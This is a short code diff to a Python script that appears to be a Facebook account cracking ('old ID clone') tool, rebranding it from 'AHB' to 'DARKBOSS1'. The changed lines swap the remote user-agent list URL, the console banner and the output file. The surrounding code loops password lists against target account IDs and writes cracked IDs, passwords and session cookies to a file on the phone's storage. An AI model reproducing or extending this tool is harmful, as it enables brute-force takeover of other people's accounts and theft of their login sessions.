@@ -98,7 +98,7 @@ class UserAgentGenerator:
     def load_user_agents_from_url(self):
         try:
             import requests
-            response = requests.get('https://raw.githubusercontent.com/Alirafiq29/AHB.py/refs/heads/main/ua.txt')
+            response = requests.get('https://raw.githubusercontent.com/darkboss1/darkboss1-oldfbid-clone.py/refs/heads/main/ua.txt')
             return response.text.splitlines()
         except Exception:
             return []
@@ -179,7 +179,7 @@ class BGRICracker:
 
     def breach_target(self, target, passlist):
         self.loop += 1
-        sys.stdout.write(f'\r  {self.color.G}[AHB] {self.loop}|{self.color.R}{len(self.oks)}|{self.color.G}{len(self.cps)}{self.color.W}')
+        sys.stdout.write(f'\r  {self.color.G}[DARKBOSS1] {self.loop}|{self.color.R}{len(self.oks)}|{self.color.G}{len(self.cps)}{self.color.W}')
         sys.stdout.flush()
         for password in passlist:
             if self.try_breach(target, password):
@@ -238,13 +238,13 @@ class BGRICracker:
     def handle_success(self, uid, password, response):
         coki = ';'.join([f"{c['name']}={c['value']}" for c in response.get('session_cookies', [])])
         print(f"\r  {self.color.G}\x1b[1;96m   ➤ SUCCESS {self.color.W}{uid}|{self.color.G}{password}{self.color.W}")
-        with open('/sdcard/AHB-OLD.txt', 'a') as f:
+        with open('/sdcard/DARKBOSS1-OLD.txt', 'a') as f:
             f.write(f'{uid}|{password}|{coki}\n')
         self.oks.append(uid)
 
     def handle_partial(self, uid, password):
         print(f"\r  {self.color.Y}\x1b[1;96m   ➤ OK {self.color.G}{uid}{self.color.Y}•\x1b[1;90m{password}{self.color.W}")
-        with open('/sdcard/AHB-OLD.txt', 'a') as f:
+        with open('/sdcard/DARKBOSS1-OLD.txt', 'a') as f:
             f.write(f'{uid}|{password}\n')
         self.cps.append(uid)
         
